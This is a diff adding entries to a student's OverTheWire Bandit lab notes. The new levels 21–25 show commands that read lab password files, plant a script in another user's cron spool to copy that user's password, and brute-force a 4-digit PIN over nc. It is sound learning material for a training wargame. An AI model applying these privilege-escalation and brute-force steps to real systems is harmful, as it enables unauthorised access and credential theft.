@@ -1,7 +1,7 @@
 # 🐧 OverTheWire: Bandit — Beginner Lab Notes (Levels 0–21)
 
 **Date:** November 9, 2026  
-**Last Updated:** November 25, 2026  
+**Last Updated:** December 1, 2026  
 **Author:** Luka Krstić (`krstic-sec`)  
 **Environment:** Ubuntu Linux (ThinkPad T560)
 
@@ -231,6 +231,66 @@ While working through the levels, I kept a physical notebook beside my keyboard 
   ```
 
 ---
+---
+
+### Level 21 ➔ Level 22: Scheduled `cron` Jobs
+- **Goal:** Find the script that automatically runs in the background as `bandit22` and see where it saves the password.
+- **My Note:** Linux uses the `cron` daemon to run scheduled tasks automatically. Looking inside `/etc/cron.d/`, there is a config file (`cronjob_bandit22`) that executes `/usr/bin/cronjob_bandit22.sh` every minute. Reading that script reveals it copies the password into a specific file inside `/tmp`, which is readable by anyone.
+- **Commands:**
+  ```bash
+  ls -la /etc/cron.d/
+  cat /etc/cron.d/cronjob_bandit22
+  cat /usr/bin/cronjob_bandit22.sh
+  cat /tmp/<target_filename>
+  ```
+
+---
+
+### Level 22 ➔ Level 23: Reading Bash Scripts & MD5 Hashing
+- **Goal:** Understand how the `cron` script dynamically generates its temporary filename using MD5 hashing and compute the same filename for `bandit23`.
+- **My Note:** Inside `/usr/bin/cronjob_bandit23.sh`, the script grabs the current username (`myname=$(whoami)`) and calculates the MD5 hash of the string `"I am user $myname"` to name the output file in `/tmp`. Since `cron` runs it as `bandit23`, I generated the exact same MD5 hash locally in my terminal to find the path. Using `cut -d ' ' -f 1` trims the trailing dash from `md5sum`.
+- **Commands:**
+  ```bash
+  cat /etc/cron.d/cronjob_bandit23
+  cat /usr/bin/cronjob_bandit23.sh
+  echo I am user bandit23 | md5sum | cut -d ' ' -f 1
+  cat /tmp/<generated_md5_hash>
+  ```
+
+---
+
+### Level 23 ➔ Level 24: Injecting a Custom Bash Script into `cron` Spool
+- **Goal:** Write a custom shell script to grab the `bandit24` password, drop it into the `cron` execution directory, and wait for it to run.
+- **My Note:** The script `/usr/bin/cronjob_bandit24.sh` runs every minute as `bandit24`, executes everything inside `/var/spool/bandit24/foo/`, and then deletes those files. I created an isolated temp directory with `mktemp -d`, set its permissions to `777` so `bandit24` could write to it, wrote a short script to redirect `/etc/bandit_pass/bandit24` into my folder, copied it to the spool directory, and waited 60 seconds.
+- **Commands:**
+  ```bash
+  DIR=$(mktemp -d)
+  chmod 777 "$DIR"
+  cat << EOF > "$DIR/getpass.sh"
+  #!/bin/bash
+  cat /etc/bandit_pass/bandit24 > "$DIR/pw24"
+  EOF
+  chmod +x "$DIR/getpass.sh"
+  cp "$DIR/getpass.sh" /var/spool/bandit24/foo/
+  # Wait 60 seconds for cron execution, then:
+  cat "$DIR/pw24"
+  rm -rf "$DIR"
+  ```
+
+---
+
+### Level 24 ➔ Level 25: Brute-Forcing a 4-Digit PIN over Localhost
+- **Goal:** Find the correct 4-digit PIN (`0000`–`9999`) by sending it alongside the current password to a daemon listening on port `30002`.
+- **My Note:** The service on `localhost:30002` expects `<bandit24_password> <PIN>` and stays open after wrong guesses. Instead of opening 10,000 separate `nc` connections, I used a Bash `for` loop to generate all 10,000 combinations at once and piped them through a single `nc` session, filtering out the noise with `grep -v`.
+- **Command:**
+  ```bash
+  PW=$(cat /etc/bandit_pass/bandit24)
+  for i in {0000..9999}; do
+      echo "$PW $i"
+  done | nc localhost 30002 | grep -v "Wrong!" | grep -v "I am the pincode checker"
+  ```
+
+---
 
 ## 💡 What I Learned So Far
 
@@ -246,3 +306,5 @@ While working through the levels, I kept a physical notebook beside my keyboard 
 10. **Service Reconnaissance & Clean Extraction (`nmap`, `sed`):** Used `nmap -sV` to pinpoint SSL services across port ranges and `sed` to cleanly extract PEM/OpenSSH key blocks without copy-paste formatting errors.
 11. **File Diffing & Non-Interactive SSH (`diff`, `ssh "..."`):** Used `diff` to isolate single-line file changes and passed remote commands directly through `ssh` to bypass `.bashrc` auto-logout traps.
 12. **Privilege Execution & Background Jobs (`SetUID`, `&`):** Understood how SetUID binaries (`-rwsr-x---`) execute with owner privileges and how to pair background `nc -l` listeners (`&`) with local client binaries.
+13. **Cron Jobs & Privilege Abuse (`/etc/cron.d/`):** Learned how scheduled tasks run automatically in the background and how misconfigured permissions on scripts or spool directories allow privilege escalation.
+14. **Bash Loops & Single-Session Brute-Forcing:** Learned how to combine `for` loops with `netcat` (`nc`) over a single pipe to test thousands of combinations quickly without connection overhead.
